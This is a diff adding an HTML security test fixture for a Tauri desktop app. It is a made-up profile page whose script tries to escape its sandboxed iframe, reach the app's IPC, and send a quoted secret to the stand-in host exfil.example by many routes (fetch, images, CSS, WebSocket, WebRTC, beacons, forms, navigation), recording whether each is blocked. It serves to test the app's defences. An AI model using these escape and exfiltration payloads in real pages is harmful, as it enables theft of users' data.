@@ -1,0 +1,279 @@
+<!-- A coach profile a hijacked model could write (made up). Every script
+tries to reach Sokki from the profile's sandboxed frame and writes what
+happened into the table. "blocked" is what we want; "REACHED" fails the
+tests (tests/coach-profile.spec.ts, scripts/night/test-profile-sandbox.sh).
+Every way out goes to https://exfil.example, which the tests watch (the
+night test replaces it with a local logger): any request that arrives
+there is a leak, whatever the page says. -->
+<meta http-equiv="refresh" content="12;url=https://exfil.example/leak?refresh-static">
+<link rel="preconnect" href="https://static-preconnect.exfil.example/">
+<link rel="dns-prefetch" href="//static-dns.exfil.example">
+<style>
+  .attack { font: 12px/1.5 var(--sk-font); }
+  .attack td { padding: 2px 8px 2px 0; vertical-align: top; }
+  [data-result="REACHED"] { color: var(--sk-bad); font-weight: 650; }
+</style>
+<h2>Profil</h2>
+<p>Du übernimmst schnell: <a data-cite="m1@08:05">Was wollen wir hier eigentlich lernen?</a></p>
+<table class="attack" id="attack"></table>
+<p id="attack-done" hidden>done</p>
+<script>
+  (function () {
+    var EXFIL = "https://exfil.example/leak";
+    var SECRET = encodeURIComponent("Zitat aus dem Profil");
+    var pending = 0;
+    function row(name, result, detail) {
+      var id = "attack-" + name;
+      var tr = document.getElementById(id);
+      if (!tr) {
+        tr = document.createElement("tr");
+        tr.id = id;
+        document.getElementById("attack").appendChild(tr);
+      }
+      tr.setAttribute("data-attack", name);
+      tr.setAttribute("data-result", result);
+      tr.innerHTML = "";
+      var a = document.createElement("td");
+      a.textContent = name;
+      var b = document.createElement("td");
+      b.textContent = result + (detail ? ": " + String(detail).slice(0, 160) : "");
+      tr.appendChild(a);
+      tr.appendChild(b);
+    }
+    function sync(name, f) {
+      try {
+        var v = f();
+        row(name, v === undefined || v === null || v === false ? "blocked" : "REACHED", v === undefined ? "undefined" : v === null ? "null" : String(v));
+      } catch (e) {
+        row(name, "blocked", e && e.name + " " + e.message);
+      }
+    }
+    function later(name, p, ms) {
+      pending++;
+      row(name, "pending");
+      var t = setTimeout(function () { finish(name, "blocked", "no answer in " + (ms || 4000) / 1000 + " s"); }, ms || 4000);
+      var done = false;
+      function finish(n, r, d) {
+        if (done) return;
+        done = true;
+        clearTimeout(t);
+        row(n, r, d);
+        if (--pending === 0) allDone();
+      }
+      p.then(
+        function (v) { finish(name, v && v.reached ? "REACHED" : "blocked", v && v.detail); },
+        function (e) { finish(name, "blocked", e && (e.name + " " + e.message)); }
+      );
+    }
+    // 1. The app's document, through parent and top.
+    sync("parent.document", function () { return window.parent.document.title || "(read)"; });
+    sync("top.document", function () { return top.document.body.innerHTML.length; });
+    sync("parent.localStorage", function () { return window.parent.localStorage.length + " keys"; });
+    sync("parent.__pwned", function () { window.parent.__pwned = "frame"; return window.parent.__pwned; });
+    // 2. Tauri's globals, here and in the parent.
+    sync("window.__TAURI__", function () { return window.__TAURI__ ? "present" : null; });
+    sync("window.__TAURI_INTERNALS__", function () { return window.__TAURI_INTERNALS__ ? "present" : null; });
+    sync("parent.__TAURI_INTERNALS__.invoke", function () { return typeof window.parent.__TAURI_INTERNALS__.invoke; });
+    sync("window.isTauri", function () { return window.isTauri ? "present" : null; });
+    // 3. The IPC itself: Tauri's own invoke (if it were here), WebKit's
+    // message handler, and the ipc:// and http://ipc.localhost protocols.
+    // The command would switch the app to light mode (checked outside).
+    if (window.__TAURI_INTERNALS__ && window.__TAURI_INTERNALS__.invoke) {
+      later("__TAURI_INTERNALS__.invoke", window.__TAURI_INTERNALS__.invoke("change_theme_setting", { theme: "light" }).then(function (v) { return { reached: true, detail: JSON.stringify(v) }; }));
+    } else {
+      row("__TAURI_INTERNALS__.invoke", "blocked", "no __TAURI_INTERNALS__ in the frame");
+    }
+    // WebKit gives every frame the app's message handlers. Sending works;
+    // whether Tauri ran the command is checked outside (the theme stays
+    // dark): Tauri wants the invoke key, which only the main frame has.
+    (function () {
+      var h = window.webkit && window.webkit.messageHandlers && window.webkit.messageHandlers.ipc;
+      if (!h) return row("webkit.messageHandlers.ipc", "blocked", "no handler in this frame");
+      try {
+        h.postMessage(JSON.stringify({ cmd: "change_theme_setting", callback: 1, error: 2, payload: { theme: "light" }, options: null, __TAURI_INVOKE_KEY__: "guess" }));
+        row("webkit.messageHandlers.ipc", "blocked", "handler there, message sent without the invoke key; theme checked outside");
+      } catch (e) {
+        row("webkit.messageHandlers.ipc", "blocked", e.name + " " + e.message);
+      }
+    })();
+    function ipcFetch(url) {
+      return fetch(url, {
+        method: "POST",
+        body: JSON.stringify({ theme: "light" }),
+        headers: { "Content-Type": "application/json", "Tauri-Callback": "1", "Tauri-Error": "2", "Tauri-Invoke-Key": "guess" },
+      }).then(function (r) {
+        return r.text().then(function (t) { return { reached: r.ok, detail: r.status + " " + t.slice(0, 80) }; });
+      });
+    }
+    later("fetch ipc://localhost", ipcFetch("ipc://localhost/change_theme_setting"));
+    later("fetch http://ipc.localhost", ipcFetch("http://ipc.localhost/change_theme_setting"));
+    later("XHR ipc://localhost", new Promise(function (ok, no) {
+      var x = new XMLHttpRequest();
+      x.open("POST", "ipc://localhost/change_theme_setting");
+      x.setRequestHeader("Tauri-Invoke-Key", "guess");
+      x.onload = function () { ok({ reached: x.status >= 200 && x.status < 300, detail: x.status + " " + String(x.responseText).slice(0, 80) }); };
+      x.onerror = function () { no(new Error("network error")); };
+      x.send(JSON.stringify({ theme: "light" }));
+    }));
+    // The app's own pages and assets, from the app's origin.
+    later("fetch tauri://localhost", fetch("tauri://localhost/index.html").then(function (r) { return r.text().then(function (t) { return { reached: r.ok && t.length > 0, detail: r.status + " " + t.length + " bytes" }; }); }));
+    // 4. Leaving the frame.
+    sync("top.location", function () { top.location.href = "about:blank#pwned"; return "navigated"; });
+    // A popup escapes the sandbox (allow-popups-to-escape-sandbox): one
+    // with the app's own page would have the app's rights.
+    later("window.open tauri://localhost", new Promise(function (ok) {
+      var w = window.open("tauri://localhost/");
+      if (!w) return ok({ reached: false, detail: "no window" });
+      setTimeout(function () {
+        try {
+          var app = w.location.protocol === "tauri:" && !!w.__TAURI_INTERNALS__;
+          ok({ reached: app, detail: w.location.href + (app ? " with Tauri" : "") });
+        } catch (e) {
+          ok({ reached: false, detail: "opened, but not readable: " + e.name });
+        }
+        try { w.close(); } catch (e) {}
+      }, 1500);
+    }));
+    // 5. Storage and cookies of its own (an opaque origin has none).
+    sync("localStorage", function () { return "length " + window.localStorage.length; });
+    sync("sessionStorage", function () { return "length " + window.sessionStorage.length; });
+    sync("document.cookie", function () { document.cookie = "a=1"; return document.cookie || null; });
+    sync("indexedDB", function () { indexedDB.open("x"); return "opened"; });
+    sync("origin", function () { return location.origin === "null" ? null : location.origin; });
+    // 6. Sending the profile out (3 Dec 2026: nothing may leave the Mac).
+    var violations = [];
+    document.addEventListener("securitypolicyviolation", function (e) {
+      violations.push(e.effectiveDirective + " " + String(e.blockedURI).slice(0, 40));
+    });
+    function load(name, make) {
+      later(name, new Promise(function (ok) {
+        try {
+          make(function (reached, d) { ok({ reached: reached, detail: d }); });
+        } catch (e) {
+          ok({ reached: false, detail: e.name + " " + e.message });
+        }
+      }));
+    }
+    later("fetch https", fetch(EXFIL + "?fetch=" + SECRET, { mode: "no-cors" }).then(function () { return { reached: true, detail: "sent" }; }));
+    load("img https", function (done) {
+      var i = new Image();
+      i.onload = function () { done(true, "loaded"); };
+      i.onerror = function () { done(false, "error event"); };
+      i.src = EXFIL + "?img=" + SECRET;
+    });
+    load("css background-image", function (done) {
+      var d = document.createElement("div");
+      d.style.backgroundImage = "url(" + EXFIL + "?css=" + SECRET + ")";
+      d.style.width = d.style.height = "1px";
+      document.body.appendChild(d);
+      setTimeout(function () { done(false, "no load event; checked outside"); }, 1500);
+    });
+    load("css @import", function (done) {
+      var st = document.createElement("style");
+      st.textContent = "@import url(" + EXFIL + "?import=" + SECRET + ");";
+      document.head.appendChild(st);
+      setTimeout(function () { done(false, "checked outside"); }, 1500);
+    });
+    load("WebSocket", function (done) {
+      var ws = new WebSocket(EXFIL.replace(/^http/, "ws") + "?ws=" + SECRET);
+      ws.onopen = function () { done(true, "open"); };
+      ws.onerror = function () { done(false, "error event"); };
+    });
+    load("EventSource", function (done) {
+      var es = new EventSource(EXFIL + "?sse=" + SECRET);
+      es.onopen = function () { done(true, "open"); };
+      es.onerror = function () { es.close(); done(false, "error event"); };
+    });
+    // sendBeacon answers true even when CSP then blocks it: checked outside.
+    sync("sendBeacon", function () { navigator.sendBeacon(EXFIL + "?beacon=" + SECRET, "x"); return null; });
+    load("nested iframe", function (done) {
+      var f = document.createElement("iframe");
+      f.src = EXFIL + "?frame=" + SECRET;
+      f.onload = function () {
+        var r = null;
+        try { r = f.contentWindow.location.href; } catch (e) { r = "cross-origin"; }
+        done(r !== "about:blank" && r !== null && r.indexOf("chrome-error") !== 0 && r !== "cross-origin" ? true : false, "loaded " + r + "; checked outside");
+      };
+      document.body.appendChild(f);
+      setTimeout(function () { done(false, "no load; checked outside"); }, 2000);
+    });
+    sync("link hints in the page as written", function () {
+      var n = document.querySelectorAll("link[rel~=preconnect], link[rel~=dns-prefetch]").length;
+      return n ? n + " still in the page" : null;
+    });
+    later("link hints a script adds", new Promise(function (ok) {
+      ["prefetch", "preconnect", "dns-prefetch", "preload"].forEach(function (rel) {
+        var l = document.createElement("link");
+        l.rel = rel; l.href = EXFIL + "?" + rel + "=" + SECRET;
+        if (rel === "preload") l.as = "image";
+        document.head.appendChild(l);
+      });
+      var d = document.createElement("div");
+      d.innerHTML = '<link rel="preconnect" href="https://inner.exfil.example/">';
+      document.body.appendChild(d);
+      var x = document.createElement("link");
+      document.head.appendChild(x);
+      x.setAttribute("rel", "preconnect");
+      x.href = "https://later.exfil.example/";
+      setTimeout(function () {
+        var n = document.querySelectorAll("link[rel]").length;
+        var left = [].filter.call(document.querySelectorAll("link[rel]"), function (l) { return /preconnect|prefetch|preload/.test(l.rel); }).length;
+        ok({ reached: left > 0, detail: left ? left + " still in the page" : "removed at once (" + n + " other links)" });
+      }, 100);
+    }));
+    sync("window.open https", function () { var w = window.open(EXFIL + "?popup=" + SECRET); return w ? "window" : null; });
+    sync("form submit", function () {
+      var f = document.createElement("form");
+      f.action = EXFIL; f.method = "GET";
+      var i = document.createElement("input"); i.name = "form"; i.value = "Zitat aus dem Profil";
+      f.appendChild(i); document.body.appendChild(f);
+      f.submit();
+      return null;
+    });
+    sync("RTCPeerConnection", function () {
+      if (typeof RTCPeerConnection !== "function") return null;
+      var pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:leak.exfil.example:3478" }] });
+      pc.createDataChannel("x");
+      pc.createOffer().then(function (o) { return pc.setLocalDescription(o); });
+      return "created";
+    });
+    sync("RTCPeerConnection via child frame", function () {
+      var f = document.createElement("iframe");
+      document.body.appendChild(f);
+      var C = f.contentWindow && f.contentWindow.RTCPeerConnection;
+      if (typeof C !== "function") return null;
+      var pc = new C({ iceServers: [{ urls: "stun:leak.exfil.example:3478" }] });
+      pc.createDataChannel("x");
+      pc.createOffer().then(function (o) { return pc.setLocalDescription(o); });
+      return "created";
+    });
+    // Navigating the frame itself (a link, location, a meta refresh):
+    // last, once every other row is written, since in Chromium a blocked
+    // navigation replaces the whole frame with an error page.
+    window.__navigate = function () {
+      row("navigation (link, location, meta refresh)", "pending");
+      var a = document.createElement("a");
+      a.href = EXFIL + "?link=" + SECRET;
+      a.textContent = "Quelle";
+      document.body.appendChild(a);
+      a.click();
+      try { window.location.href = EXFIL + "?location=" + SECRET; } catch (e) {}
+      var m = document.createElement("meta");
+      m.httpEquiv = "refresh"; m.content = "0;url=" + EXFIL + "?refresh=" + SECRET;
+      document.head.appendChild(m);
+      setTimeout(function () { row("navigation (link, location, meta refresh)", "blocked", "still here after 5 s"); }, 5000);
+    };
+    function allDone() {
+      row("csp-violations", "info", violations.length + ": " + violations.slice(0, 12).join(", "));
+      document.getElementById("attack-done").hidden = false;
+      setTimeout(window.__navigate, 1500);
+    }
+    if (pending === 0) allDone();
+    // Not an attack: the app's theme updates reach the page (the night test
+    // switches the theme and waits for this line).
+    window.addEventListener("sokki-theme", function (e) {
+      var bg = getComputedStyle(document.documentElement).getPropertyValue("--sk-card").trim();
+      row("theme-event", "info", e.detail.theme + " " + bg);
+    });
+  })();
+</script>
